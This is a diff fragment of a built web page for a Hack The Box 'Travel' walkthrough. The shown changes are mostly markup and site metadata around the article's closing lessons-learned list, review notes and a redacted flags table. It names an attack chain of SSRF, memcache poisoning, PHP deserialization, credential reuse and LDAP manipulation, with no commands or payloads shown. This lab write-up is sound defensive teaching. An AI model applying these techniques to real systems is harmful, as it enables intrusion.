 <h3 id="key-vulnerabilities-exploited">Key Vulnerabilities Exploited</h3>
 <ol>
-<li><strong>Exposed <code>.git</code> directory</strong> → Always remove <code>.git</code> before deployment, or block it in web server config</li>
+<li><strong>Exposed <code class="article-code-short">.git</code> directory</strong> → Always remove <code class="article-code-short">.git</code> before deployment, or block it in web server config</li>
 <li><strong>SSRF via curl</strong> → Never pass user input directly to curl. Use allowlists for URLs</li>
 <li><strong>Weak SSRF filter</strong> → Blocklists fail. Use URL parsers and verify against an allowlist of domains</li>
 <li><strong>PHP deserialization</strong> → Don't store user-controlled data in caches that get deserialized. Use JSON instead of PHP serialization</li>
 <li><strong>Database backups in web root</strong> → Backups should never be in publicly accessible directories</li>
-<li><strong>Password reuse</strong> → Do not reuse passwords across systems</li>
+<li><strong>Password reuse</strong> → Never reuse passwords across systems</li>
 <li><strong>Viminfo leakage</strong> → Sensitive edits should use <code>set viminfo=</code> or editors that don't log history</li>
 <li><strong>LDAP without proper access controls</strong> → LDAP admins should be heavily restricted; monitor for unauthorized modifications</li>
 </ol>
 <h3 id="review-notes">Review notes</h3>
 <ul>
-<li><strong>Enumeration is everything.</strong> We found three vhosts, then a <code>.git</code> directory, then source code, then a vulnerability chain.</li>
+<li><strong>Enumeration is everything.</strong> We found three vhosts, then a <code class="article-code-short">.git</code> directory, then source code, then a vulnerability chain.</li>
 <li><strong>Read the source.</strong> The code told us exactly how the cache key was generated and exactly how to bypass the filter.</li>
 <li><strong>Think in chains.</strong> No single bug gave us root. It took SSRF → cache poisoning → deserialization → credential reuse → LDAP manipulation.</li>
 <li><strong>Do not give up on 403s.</strong> A forbidden directory listing doesn't mean forbidden files.</li>
-<li><strong>Check everything.</strong> <code>.viminfo</code> is often overlooked but contains deleted credentials.</li>
+<li><strong>Check everything.</strong> <code class="article-code-short">.viminfo</code> is often overlooked but contains deleted credentials.</li>
 </ul>
 <hr>
 <h2 id="flags">Flags</h2>
@@ -704,16 +708,15 @@ root@travel:~#
 </tr>
 <tr>
 <td>Root</td>
-<td><code>/root/root.txt</code></td>
+<td><code class="article-code-short">/root/root.txt</code></td>
 <td><code>4b10d5[redacted]f045abc5</code></td>
 </tr>
 </tbody></table>
-<hr>2d:["$","div",null,{"className":"article-layout shell","children":[["$","aside",null,{"className":"article-context","aria-label":"Article context","data-motion":"fade","children":[["$","$L32",null,{"headings":[{"id":"introduction-the-big-picture","label":"Introduction: The Big Picture"},{"id":"phase-1-external-reconnaissance-mapping-the-attack-surface","label":"Phase 1: External Reconnaissance: Mapping the Attack Surface"},{"id":"phase-2-finding-the-entry-point-the-exposed-git-repository","label":"Phase 2: Finding the Entry Point: The Exposed Git Repository"},{"id":"phase-3-source-code-analysis-understanding-the-application","label":"Phase 3: Source Code Analysis: Understanding the Application"},{"id":"phase-4-exploiting-the-vulnerability-chain","label":"Phase 4: Exploiting the Vulnerability Chain"},{"id":"phase-5-post-exploitation-escaping-the-container","label":"Phase 5: Post-Exploitation: Escaping the Container"},{"id":"phase-6-moving-to-the-host-via-ssh","label":"Phase 6: Moving to the Host via SSH"},{"id":"phase-7-privilege-escalation-to-root-via-ldap","label":"Phase 7: Privilege Escalation to Root via LDAP"},{"id":"phase-8-lessons-learned-and-defense","label":"Phase 8: Lessons Learned & Defense"},{"id":"flags","label":"Flags"}]}],["$","div",null,{"className":"article-provenance","children":[["$","span",null,{"children":"Source"}],["$","p",null,{"children":"Technical source and supporting notes."}],["$","a",null,{"href":"https://github.com/CyberKareem/OSWE-Prep/blob/3aee13cd377cbe7fe3c4c69c628157d7840f7800/HTB-Travel.md","target":"_blank","rel":"nofollow noopener noreferrer","children":["Immutable source revision",["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","small",null,{"children":["CyberKareem/OSWE-Prep",", commit 3aee13cd377c",""]}]]}],[["$","div","source-context-0",{"className":"article-review-note article-review-source-context","children":[["$","span",null,{"children":"Source context"}],["$","p",null,{"children":"Based on Abdullah Kareem's public preparation notes and edited for clarity. Commands and technical claims remain tied to the documented lab and tool versions; this page does not add new solution steps or imply Hack The Box endorsement."}],null]}],["$","div","editorial-correction-1",{"className":"article-review-note article-review-editorial-correction","children":[["$","span",null,{"children":"Reusable artifacts removed"}],["$","p",null,{"children":"6 redacted retired-lab artifact occurrences were replaced with descriptive placeholders while preserving the attack method, including credentials, keys, tickets, hashes, flags, private links, or encoded material."}],null]}]]]}],["$","div",null,{"className":"article-prose","dangerouslySetInnerHTML":{"__html":"$33"}}]]}]
-2e:["$","section",null,{"className":"article-thread shell","aria-labelledby":"article-thread-title","children":[["$","header",null,{"className":"article-thread-heading","children":[["$","p",null,{"className":"section-kicker","children":"Further reading"}],["$","h2",null,{"id":"article-thread-title","children":"Evidence connected to this article."}]]}],["$","nav",null,{"aria-label":"Evidence connected to this article","children":["$","ol",null,{"className":"article-thread-list","role":"list","children":[["$","li","Authorized lab collection-/writing/?category=labs#writing-search-title",{"children":["$","$La",null,{"href":"/writing/?category=labs#writing-search-title","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"01"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Authorized lab collection"}],["$","strong",null,{"children":"Retired Hack The Box walkthroughs"}],["$","span",null,{"children":"Browse retired-machine notes under the same authorization boundary."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-crossfit-walkthrough",{"children":["$","$La",null,{"href":"/writing/hackthebox-crossfit-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"02"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":"Hack The Box: CrossFit Walkthrough"}],["$","span",null,{"children":"More in Hack The Box."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-codeparttwo-walkthrough",{"children":["$","$La",null,{"href":"/writing/hackthebox-codeparttwo-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"03"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":"Hack The Box: CodePartTwo Walkthrough"}],["$","span",null,{"children":"More in Hack The Box."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}]]}]}],["$","a",null,{"className":"article-inline-top","href":"#main-content","children":["Back to article start ",["$","span",null,{"aria-hidden":"true","children":"↑"}]]}]]}]
-2f:["$","footer",null,{"className":"site-footer","children":[["$","div",null,{"className":"shell footer-main","children":[["$","div",null,{"children":[["$","$La",null,{"className":"brand footer-brand","href":"/","prefetch":false,"children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","p",null,{"children":"Abdullah Kareem · Penetration Tester · Security Researcher"}],["$","a",null,{"className":"footer-email","href":"mailto:info@cyberkareem.com","children":"info@cyberkareem.com"}]]}],["$","div",null,{"className":"footer-link-groups","children":[["$","nav",null,{"className":"footer-site-nav","aria-label":"Site pages","children":[["$","$La","Projects",{"href":"/projects","prefetch":false,"children":"Projects"}],["$","$La","Research",{"href":"/research","prefetch":false,"children":"Research"}],["$","$La","Writing",{"href":"/writing","prefetch":false,"children":"Writing"}],["$","$La","Services",{"href":"/services","prefetch":false,"children":"Services"}],["$","$La","Contact",{"href":"/contact","prefetch":false,"children":"Contact"}],["$","$La","Policies",{"href":"/policies","prefetch":false,"children":"Policies"}]]}],["$","nav",null,{"className":"social-links","aria-label":"Contact and public profiles","children":[["$","a","LinkedIn",{"href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noreferrer","children":["LinkedIn"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","GitHub",{"href":"https://github.com/CyberKareem","target":"_blank","rel":"noreferrer","children":["GitHub"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","X",{"href":"https://x.com/cyberkareem","target":"_blank","rel":"noreferrer","children":["X"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]]}],["$","div",null,{"className":"shell footer-bottom","children":["$","span",null,{"children":"© 2026 Abdullah Kareem"}]}]]}]
-34:T58a,{"@context":"https://schema.org","@graph":[{"@type":"BlogPosting","@id":"https://cyberkareem.com/writing/hackthebox-travel-walkthrough/#article","headline":"Hack The Box: Travel Walkthrough","description":"An exposed Git repository documented an SSRF chain that poisoned memcache with a PHP object for code execution, a forgotten database backup yielded lynik-admin's SSH password, and LDAP write access added a sudo-group user with an attacker key.","url":"https://cyberkareem.com/writing/hackthebox-travel-walkthrough/","datePublished":"2026-06-11T10:54:17.000Z","dateModified":"2026-06-11T10:54:17.000Z","wordCount":3493,"articleSection":"Hack The Box","isBasedOn":"https://github.com/CyberKareem/OSWE-Prep/blob/3aee13cd377cbe7fe3c4c69c628157d7840f7800/HTB-Travel.md","author":{"@id":"https://cyberkareem.com/#person"},"publisher":{"@id":"https://cyberkareem.com/#person"},"image":"https://cyberkareem.com/social/v2/writing/hackthebox-travel-walkthrough.png","mainEntityOfPage":"https://cyberkareem.com/writing/hackthebox-travel-walkthrough/"},{"@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://cyberkareem.com/"},{"@type":"ListItem","position":2,"name":"Writing","item":"https://cyberkareem.com/writing/"},{"@type":"ListItem","position":3,"name":"Hack The Box: Travel Walkthrough","item":"https://cyberkareem.com/writing/hackthebox-travel-walkthrough/"}]}]}30:["$","script",null,{"type":"application/ld+json","dangerouslySetInnerHTML":{"__html":"$34"}}]
-27:[["$","meta","0",{"charSet":"utf-8"}],["$","meta","1",{"name":"viewport","content":"width=device-width, initial-scale=1"}],["$","meta","2",{"name":"theme-color","content":"#f0efec"}],["$","meta","3",{"name":"color-scheme","content":"light"}]]
-24:null
-2a:[["$","title","0",{"children":"Hack The Box: Travel Walkthrough | CyberKareem"}],["$","meta","1",{"name":"description","content":"An exposed Git repository documented an SSRF chain that poisoned memcache with a PHP object for code execution, a forgotten database backup yielded."}],["$","meta","2",{"name":"application-name","content":"CyberKareem"}],["$","link","3",{"rel":"author","href":"https://cyberkareem.com"}],["$","meta","4",{"name":"author","content":"Abdullah Kareem"}],["$","link","5",{"rel":"manifest","href":"/site.webmanifest","crossOrigin":"$undefined"}],["$","meta","6",{"name":"keywords","content":"CyberKareem,Abdullah Kareem,security researcher,penetration tester,CVE researcher,offensive security,responsible disclosure,web application penetration testing,API security assessment,mobile application security,cloud security review,AWS security assessment,Azure security assessment,Google Cloud security assessment,application security consulting,smart contract security review"}],["$","meta","7",{"name":"referrer","content":"strict-origin-when-cross-origin"}],["$","meta","8",{"name":"creator","content":"Abdullah Kareem"}],["$","meta","9",{"name":"publisher","content":"CyberKareem"}],["$","meta","10",{"name":"robots","content":"noindex, follow"}],["$","link","11",{"rel":"canonical","href":"https://cyberkareem.com/writing/hackthebox-travel-walkthrough/"}],["$","meta","12",{"property":"og:title","content":"Hack The Box: Travel Walkthrough"}],["$","meta","13",{"property":"og:description","content":"An exposed Git repository documented an SSRF chain that poisoned memcache with a PHP object for code execution, a forgotten database backup yielded."}],["$","meta","14",{"property":"og:url","content":"https://cyberkareem.com/writing/hackthebox-travel-walkthrough/"}],["$","meta","15",{"property":"og:site_name","content":"CyberKareem"}],["$","meta","16",{"property":"og:locale","content":"en_US"}],["$","meta","17",{"property":"og:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-travel-walkthrough.png"}],["$","meta","18",{"property":"og:image:secure_url","content":"https://cyberkareem.com/social/v2/writing/hackthebox-travel-walkthrough.png"}],["$","meta","19",{"property":"og:image:type","content":"image/png"}],["$","meta","20",{"property":"og:image:width","content":"1200"}],["$","meta","21",{"property":"og:image:height","content":"630"}],["$","meta","22",{"property":"og:image:alt","content":"Hack The Box: Travel Walkthrough | Hack The Box by CyberKareem"}],["$","meta","23",{"property":"og:type","content":"article"}],["$","meta","24",{"property":"article:published_time","content":"2026-06-11T10:54:17.000Z"}],["$","meta","25",{"property":"article:modified_time","content":"2026-06-11T10:54:17.000Z"}],["$","meta","26",{"property":"article:author","content":"https://cyberkareem.com"}],["$","meta","27",{"name":"twitter:card","content":"summary_large_image"}],["$","meta","28",{"name":"twitter:creator","content":"@CyberKareem"}],["$","meta","29",{"name":"twitter:title","content":"Hack The Box: Travel Walkthrough"}],["$","meta","30",{"name":"twitter:description","content":"An exposed Git repository documented an SSRF chain that poisoned memcache with a PHP object for code execution, a forgotten database backup yielded."}],["$","meta","31",{"name":"twitter:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-travel-walkthrough.png"}],["$","meta","32",{"name":"twitter:image:alt","content":"Hack The Box: Travel Walkthrough | Hack The Box by CyberKareem"}],["$","meta","33",{"name":"twitter:image:width","content":"1200"}],["$","meta","34",{"name":"twitter:image:height","content":"630"}],["$","link","35",{"rel":"icon","href":"/favicon.ico","type":"image/x-icon","sizes":"32x32"}],["$","link","36",{"rel":"icon","href":"/icon.svg","type":"image/svg+xml"}],["$","link","37",{"rel":"icon","href":"/icon-192.png","type":"image/png","sizes":"192x192"}],["$","link","38",{"rel":"icon","href":"/icon-512.png","type":"image/png","sizes":"512x512"}],["$","link","39",{"rel":"apple-touch-icon","href":"/apple-touch-icon.png","sizes":"180x180"}],"$L35"]
+<hr>2e:["$","div",null,{"className":"article-layout shell","children":[["$","aside",null,{"className":"article-context","aria-label":"Article context","data-motion":"fade","children":[["$","$L4",null,{"children":["$","$L33",null,{"headings":[{"id":"introduction-the-big-picture","label":"Introduction: The Big Picture"},{"id":"phase-1-external-reconnaissance-mapping-the-attack-surface","label":"Phase 1: External Reconnaissance: Mapping the Attack Surface"},{"id":"phase-2-finding-the-entry-point-the-exposed-git-repository","label":"Phase 2: Finding the Entry Point: The Exposed Git Repository"},{"id":"phase-3-source-code-analysis-understanding-the-application","label":"Phase 3: Source Code Analysis: Understanding the Application"},{"id":"phase-4-exploiting-the-vulnerability-chain","label":"Phase 4: Exploiting the Vulnerability Chain"},{"id":"phase-5-post-exploitation-escaping-the-container","label":"Phase 5: Post-Exploitation: Escaping the Container"},{"id":"phase-6-moving-to-the-host-via-ssh","label":"Phase 6: Moving to the Host via SSH"},{"id":"phase-7-privilege-escalation-to-root-via-ldap","label":"Phase 7: Privilege Escalation to Root via LDAP"},{"id":"phase-8-lessons-learned-and-defense","label":"Phase 8: Lessons Learned & Defense"},{"id":"flags","label":"Flags"}]}]}],["$","div",null,{"className":"article-provenance","children":[["$","span",null,{"children":"Source"}],["$","p",null,{"children":"Technical source and supporting notes."}],["$","a",null,{"href":"https://github.com/CyberKareem/OSWE-Prep/blob/3aee13cd377cbe7fe3c4c69c628157d7840f7800/HTB-Travel.md","target":"_blank","rel":"nofollow noopener noreferrer","children":["Immutable source revision",["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","small",null,{"children":[["CyberKareem",[["$","$1","0",{"children":["/",["$","wbr",null,{}],"OSWE-Prep"]}]]],", commit 3aee13cd377c",""]}]]}],[["$","div","source-context-0",{"className":"article-review-note article-review-source-context","children":[["$","span",null,{"children":"Source context"}],["$","p",null,{"children":"Based on Abdullah Kareem's public preparation notes and edited for clarity. Commands and technical claims remain tied to the documented lab and tool versions; this page does not add new solution steps or imply Hack The Box endorsement."}],null]}],["$","div","editorial-correction-1",{"className":"article-review-note article-review-editorial-correction","children":[["$","span",null,{"children":"Reusable artifacts removed"}],["$","p",null,{"children":"6 redacted retired-lab artifact occurrences were replaced with descriptive placeholders while preserving the attack method, including credentials, keys, tickets, hashes, flags, private links, or encoded material."}],null]}]]]}],["$","div",null,{"className":"article-prose","dangerouslySetInnerHTML":{"__html":"$34"}}]]}]
+2f:["$","section",null,{"className":"article-thread shell","aria-labelledby":"article-thread-title","children":[["$","header",null,{"className":"article-thread-heading","children":[["$","p",null,{"className":"section-kicker","children":"Further reading"}],["$","h2",null,{"id":"article-thread-title","children":"Evidence connected to this article."}]]}],["$","nav",null,{"aria-label":"Evidence connected to this article","children":["$","ol",null,{"className":"article-thread-list","role":"list","children":[["$","li","Authorized lab collection-/writing/?category=labs#writing-finder",{"children":["$","$Ld",null,{"href":"/writing/?category=labs#writing-finder","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"01"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Authorized lab collection"}],["$","strong",null,{"children":["Retired Hack The Box walkthroughs",[]]}],["$","span",null,{"children":"Browse retired-machine notes under the same authorization boundary."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-vessel-walkthrough",{"children":["$","$Ld",null,{"href":"/writing/hackthebox-vessel-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"02"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":["Hack The Box: Vessel Walkthrough",[]]}],["$","span",null,{"children":"From the OSWE Prep series."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-unobtainium-walkthrough",{"children":["$","$Ld",null,{"href":"/writing/hackthebox-unobtainium-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"03"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":["Hack The Box: Unobtainium Walkthrough",[]]}],["$","span",null,{"children":"From the OSWE Prep series."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}]]}]}],["$","a",null,{"className":"article-inline-top","href":"#main-content","children":["Back to article start ",["$","span",null,{"aria-hidden":"true","children":"↑"}]]}]]}]
+30:["$","footer",null,{"className":"site-footer","children":[["$","div",null,{"className":"shell footer-main","children":[["$","div",null,{"children":[["$","$Ld",null,{"className":"brand footer-brand","href":"/","children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","p",null,{"children":"Abdullah Kareem · Penetration Tester · Security Researcher"}],["$","a",null,{"className":"footer-email","href":"mailto:info@cyberkareem.com","children":"info@cyberkareem.com"}]]}],["$","div",null,{"className":"footer-link-groups","children":[["$","nav",null,{"className":"footer-site-nav","aria-label":"Site pages","children":[["$","$Ld","Projects",{"href":"/projects","children":"Projects"}],["$","$Ld","Research",{"href":"/research","children":"Research"}],["$","$Ld","Writing",{"href":"/writing","children":"Writing"}],["$","$Ld","Services",{"href":"/services","children":"Services"}],["$","$Ld","Contact",{"href":"/contact","children":"Contact"}],["$","$Ld","Policies",{"href":"/policies","children":"Policies"}]]}],["$","nav",null,{"className":"social-links","aria-label":"Contact and public profiles","children":[["$","a","LinkedIn",{"href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noreferrer","children":["LinkedIn"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","GitHub",{"href":"https://github.com/CyberKareem","target":"_blank","rel":"noreferrer","children":["GitHub"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","X",{"href":"https://x.com/cyberkareem","target":"_blank","rel":"noreferrer","children":["X"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]]}],["$","div",null,{"className":"shell footer-bottom","children":["$","span",null,{"children":["© ",2026," Abdullah Kareem"]}]}]]}]
+35:T58a,{"@context":"https://schema.org","@graph":[{"@type":"BlogPosting","@id":"https://cyberkareem.com/writing/hackthebox-travel-walkthrough/#article","headline":"Hack The Box: Travel Walkthrough","description":"An exposed Git repository documented an SSRF chain that poisoned memcache with a PHP object for code execution, a forgotten database backup yielded lynik-admin's SSH password, and LDAP write access added a sudo-group user with an attacker key.","url":"https://cyberkareem.com/writing/hackthebox-travel-walkthrough/","datePublished":"2026-06-11T10:54:17.000Z","dateModified":"2026-06-11T10:54:17.000Z","wordCount":3486,"articleSection":"Hack The Box","isBasedOn":"https://github.com/CyberKareem/OSWE-Prep/blob/3aee13cd377cbe7fe3c4c69c628157d7840f7800/HTB-Travel.md","author":{"@id":"https://cyberkareem.com/#person"},"publisher":{"@id":"https://cyberkareem.com/#person"},"image":"https://cyberkareem.com/social/v2/writing/hackthebox-travel-walkthrough.png","mainEntityOfPage":"https://cyberkareem.com/writing/hackthebox-travel-walkthrough/"},{"@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://cyberkareem.com/"},{"@type":"ListItem","position":2,"name":"Writing","item":"https://cyberkareem.com/writing/"},{"@type":"ListItem","position":3,"name":"Hack The Box: Travel Walkthrough","item":"https://cyberkareem.com/writing/hackthebox-travel-walkthrough/"}]}]}31:["$","script",null,{"type":"application/ld+json","dangerouslySetInnerHTML":{"__html":"$35"}}]
+27:[["$","meta","0",{"charSet":"utf-8"}],["$","meta","1",{"name":"viewport","content":"width=device-width, initial-scale=1"}],["$","meta","2",{"name":"theme-color","content":"#131316"}],["$","meta","3",{"name":"color-scheme","content":"light"}]]
 36:I[6869,[],"IconMark"]
-35:["$","$L36","40",{}]
+24:null
+2a:[["$","title","0",{"children":"Hack The Box: Travel Walkthrough | CyberKareem"}],["$","meta","1",{"name":"description","content":"An exposed Git repository documented an SSRF chain that poisoned memcache with a PHP object for code execution..."}],["$","meta","2",{"name":"application-name","content":"CyberKareem"}],["$","link","3",{"rel":"author","href":"https://cyberkareem.com"}],["$","meta","4",{"name":"author","content":"Abdullah Kareem"}],["$","link","5",{"rel":"manifest","href":"/site.webmanifest","crossOrigin":"$undefined"}],["$","meta","6",{"name":"keywords","content":"CyberKareem,Abdullah Kareem,security researcher,penetration tester,CVE researcher,offensive security,responsible disclosure,web application penetration testing,API security assessment,mobile application security,cloud security review,AWS security assessment,Azure security assessment,Google Cloud security assessment,application security consulting,smart contract security review"}],["$","meta","7",{"name":"referrer","content":"strict-origin-when-cross-origin"}],["$","meta","8",{"name":"creator","content":"Abdullah Kareem"}],["$","meta","9",{"name":"publisher","content":"CyberKareem"}],["$","meta","10",{"name":"robots","content":"noindex, follow"}],["$","link","11",{"rel":"canonical","href":"https://cyberkareem.com/writing/hackthebox-travel-walkthrough/"}],["$","meta","12",{"property":"og:title","content":"Hack The Box: Travel Walkthrough"}],["$","meta","13",{"property":"og:description","content":"An exposed Git repository documented an SSRF chain that poisoned memcache with a PHP object for code execution..."}],["$","meta","14",{"property":"og:url","content":"https://cyberkareem.com/writing/hackthebox-travel-walkthrough/"}],["$","meta","15",{"property":"og:site_name","content":"CyberKareem"}],["$","meta","16",{"property":"og:locale","content":"en_US"}],["$","meta","17",{"property":"og:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-travel-walkthrough.png"}],["$","meta","18",{"property":"og:image:secure_url","content":"https://cyberkareem.com/social/v2/writing/hackthebox-travel-walkthrough.png"}],["$","meta","19",{"property":"og:image:type","content":"image/png"}],["$","meta","20",{"property":"og:image:width","content":"1200"}],["$","meta","21",{"property":"og:image:height","content":"630"}],["$","meta","22",{"property":"og:image:alt","content":"Hack The Box: Travel Walkthrough | Hack The Box by CyberKareem"}],["$","meta","23",{"property":"og:type","content":"article"}],["$","meta","24",{"property":"article:published_time","content":"2026-06-11T10:54:17.000Z"}],["$","meta","25",{"property":"article:modified_time","content":"2026-06-11T10:54:17.000Z"}],["$","meta","26",{"property":"article:author","content":"https://cyberkareem.com"}],["$","meta","27",{"name":"twitter:card","content":"summary_large_image"}],["$","meta","28",{"name":"twitter:creator","content":"@CyberKareem"}],["$","meta","29",{"name":"twitter:title","content":"Hack The Box: Travel Walkthrough"}],["$","meta","30",{"name":"twitter:description","content":"An exposed Git repository documented an SSRF chain that poisoned memcache with a PHP object for code execution..."}],["$","meta","31",{"name":"twitter:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-travel-walkthrough.png"}],["$","meta","32",{"name":"twitter:image:alt","content":"Hack The Box: Travel Walkthrough | Hack The Box by CyberKareem"}],["$","meta","33",{"name":"twitter:image:width","content":"1200"}],["$","meta","34",{"name":"twitter:image:height","content":"630"}],["$","link","35",{"rel":"icon","href":"/favicon.ico","type":"image/x-icon","sizes":"16x16 32x32 48x48"}],["$","link","36",{"rel":"icon","href":"/icon.svg","type":"image/svg+xml"}],["$","link","37",{"rel":"icon","href":"/icon-192.png","type":"image/png","sizes":"192x192"}],["$","link","38",{"rel":"icon","href":"/icon-512.png","type":"image/png","sizes":"512x512"}],["$","link","39",{"rel":"apple-touch-icon","href":"/apple-touch-icon.png","sizes":"180x180"}],["$","$L36","40",{}]]
